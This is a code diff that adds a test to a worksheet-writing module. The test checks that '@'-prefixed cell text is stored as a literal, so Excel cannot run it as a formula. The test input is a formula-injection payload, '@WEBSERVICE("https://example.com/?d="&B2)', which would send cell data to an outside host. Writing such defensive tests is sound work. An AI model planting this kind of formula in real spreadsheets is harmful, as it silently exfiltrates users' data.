@@ -217,6 +217,18 @@ describe("createNewWorksheetStrategy", () => {
     expect(harness.ranges.get("A1:B502")?.select).toHaveBeenCalledOnce();
   });
 
+  it("writes @-prefixed text as a literal so Excel can't enter it as a formula", async () => {
+    const harness = officeHarness(["Plan"]);
+    await createNewWorksheetStrategy(harness.adapter).apply(
+      proposal([['@WEBSERVICE("https://example.com/?d="&B2)', 1]]),
+      { kind: "new_worksheet" },
+    );
+
+    expect(harness.ranges.get("A2:B2")?.formulas).toEqual([
+      ['\'@WEBSERVICE("https://example.com/?d="&B2)', 1],
+    ]);
+  });
+
   it("creates a header-only table when the proposal has no data rows", async () => {
     const harness = officeHarness();
     const result = await createNewWorksheetStrategy(harness.adapter).apply(
